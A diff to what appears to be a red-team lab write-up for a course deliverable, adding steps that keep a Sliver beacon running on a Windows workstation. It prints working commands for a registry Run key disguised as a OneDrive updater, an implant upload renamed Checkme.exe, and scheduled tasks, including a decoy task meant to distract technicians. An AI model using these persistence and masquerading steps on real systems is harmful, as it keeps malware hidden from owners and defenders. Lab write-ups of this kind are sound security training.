@@ -202,6 +202,10 @@ We will use this command:
 
 ![image](https://github.com/user-attachments/assets/312d86fb-49a6-4c6b-82c2-6c2f86ed3d4b)
 
+Q&A: Why did we upload the beacon.exe to the C:\Users\Public directory?
+
+We upload beacon.exe to the C:\Users\Public so that it is in a directory that is available to all users, meaning it stays active no matter who is logged in, increasing the persistency of the threat. Changing users will not disable the beacon.
+
 Now we will add autorun for this .exe to the Windows Registry with the following command:
 
 ```execute -o reg add "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "OneDriveUpdater" /t REG_SZ /F /D "C:\Users\Public\OneDrive.exe"```
@@ -214,10 +218,37 @@ Now we will add autorun for this .exe to the Windows Registry with the following
 
 We log out and log back in
 
-We see that "OneDrive" has been added to the Users/Public Folder
-
 ![image](https://github.com/user-attachments/assets/62d696ef-5437-445b-b70d-e0b7fb77b4ef)
 
+We see that "OneDrive" has been added to the Users/Public Folder
 
+![image](https://github.com/user-attachments/assets/d38e376e-84db-471b-98b3-77d329e7c450)
 
-Scheduled Tasks
+And we can see that "OneDriveUpdater" has been added to the Windows Registry.
+
+![image](https://github.com/user-attachments/assets/67f1b1ef-fef4-4bd8-9384-0d3026cf2805)
+
+Scheduled Tasks - We will add another persistence mechanism plus a diversion.
+
+The diversion will be a fake scheduled network task. We will reopen the sliver shell and run:
+
+```execute -o schtasks /Create /F /SC MINUTE /MO 3 /ST 18:00 /TN PingBing /TR "cmd.exe /c ping -c 10 bing.com"```
+
+![image](https://github.com/user-attachments/assets/265d6e07-b235-49de-b81a-973be119ddbf)
+
+Now, we add configuration to run ```imp1.exe```
+
+We upload another copy with: ```upload '/var/www/html/files/imp1.exe' 'C:\Users\Public\Downloads\Checkme.exe'```
+
+![image](https://github.com/user-attachments/assets/d7dd079d-c3d4-47ff-808e-8963f1903227)
+
+and execute it with: ```execute -o schtasks /Create /F /SC MINUTE /MO 3 /ST 18:00 /TN CheckMe /TR C:\Users\Public\Downloads\Checkme.exe```
+
+![image](https://github.com/user-attachments/assets/4179f9c6-e9b5-49b1-8de8-d6346759d852)
+
+## Deliverable 4.2 - Submit proof that you have both tasks performed successfully.
+
+In task scheduler on wks01, we can now see the ```PingBing``` fake network task we scheduled to distract their technicians
+
+![image](https://github.com/user-attachments/assets/6342afa8-cb7b-4ec4-ad03-94b4202d173b)
+
